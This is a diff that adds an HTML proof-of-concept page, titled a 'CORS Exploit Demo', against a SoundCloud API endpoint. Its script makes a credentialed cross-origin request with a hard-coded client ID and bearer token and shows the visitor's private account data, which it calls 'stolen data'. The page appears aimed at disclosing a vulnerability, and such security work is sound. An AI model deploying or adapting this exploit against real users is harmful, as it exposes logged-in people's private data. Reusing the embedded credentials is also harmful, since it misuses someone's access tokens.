@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>SoundCloud Security Test</title>
+</head>
+<body>
+    <h2>CORS Exploit Demo</h2>
+    <p>If you are logged into SoundCloud, your private data will appear below:</p>
+    <pre id="result"></pre>
+
+    <script>
+        // The vulnerable endpoint
+        const targetUrl = 'https://api-mobi.soundcloud.com/me?client_id=OeDHpok8199e6vW8pnF7SljVEa4tYz6z';
+
+        // Make the malicious request
+        fetch(targetUrl, {
+            method: 'GET',
+            credentials: 'include', // Sends cookies/auth tokens
+            headers: {
+                'Authorization': 'Bearer 2-307135-1451053787-MLDOqCXJpu8Kh'
+            }
+        })
+        .then(response => response.json())
+        .then(data => {
+            // Display stolen data on the page
+            document.getElementById('result').textContent = JSON.stringify(data, null, 2);
+        })
+        .catch(error => {
+            document.getElementById('result').textContent = 'Error: ' + error.message;
+        });
+    </script>
+</body>
+</html>
